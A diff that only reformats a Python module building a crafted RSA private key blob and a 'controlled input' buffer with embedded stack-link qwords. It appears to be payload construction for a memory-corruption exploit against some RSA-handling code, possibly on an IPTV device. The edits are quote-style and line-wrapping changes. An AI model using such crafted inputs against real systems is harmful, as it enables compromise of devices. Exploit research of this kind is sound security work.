@@ -1,4 +1,5 @@
 """Crafted RSA key and controlled input."""
+
 import struct
 
 IPTV_CQW = 36
@@ -17,7 +18,7 @@ def build_controlled_input(stack_link):
         comp = (~high) & MASK64
         total = comp + addend
         addend = int(total > MASK64)
-        struct.pack_into('<Q', out, i * 8, total & MASK64)
+        struct.pack_into("<Q", out, i * 8, total & MASK64)
     return bytes(out)
 
 
@@ -30,7 +31,7 @@ def build_private_key():
     u = (1 << (64 * half)) - 2
 
     buf = bytearray(0x10 + IPTV_CQW * 8 + 5 * half * 8)
-    struct.pack_into('>II', buf, 0, IPTV_CQW, 0)
+    struct.pack_into(">II", buf, 0, IPTV_CQW, 0)
     n_off = 0x10
     p_off = n_off + IPTV_CQW * 8
     q_off = p_off + half * 8
@@ -40,7 +41,7 @@ def build_private_key():
 
     def put(off, words):
         for i, w in enumerate(words):
-            struct.pack_into('>Q', buf, off + i * 8, w)
+            struct.pack_into(">Q", buf, off + i * 8, w)
 
     put(n_off, [(p * q >> (64 * i)) & MASK64 for i in range(IPTV_CQW)])
     put(p_off, [MASK64] * half)
@@ -53,6 +54,8 @@ def build_private_key():
 
 # Two 0x390-byte slots; zero-pad to 0x720 bytes.
 PRIV_KEY = build_private_key()
-PRIV_KEY += b'\x00' * (0x720 - len(PRIV_KEY))
+PRIV_KEY += b"\x00" * (0x720 - len(PRIV_KEY))
 # 18 crafted qwords + 14 zero qwords + 4 stack qwords = 36 qwords.
-CONTROLLED_INPUT = build_controlled_input(STACK_LINK) + bytes((IPTV_HALF_CQW - 4 + 4) * 8)
+CONTROLLED_INPUT = build_controlled_input(STACK_LINK) + bytes(
+    (IPTV_HALF_CQW - 4 + 4) * 8
+)
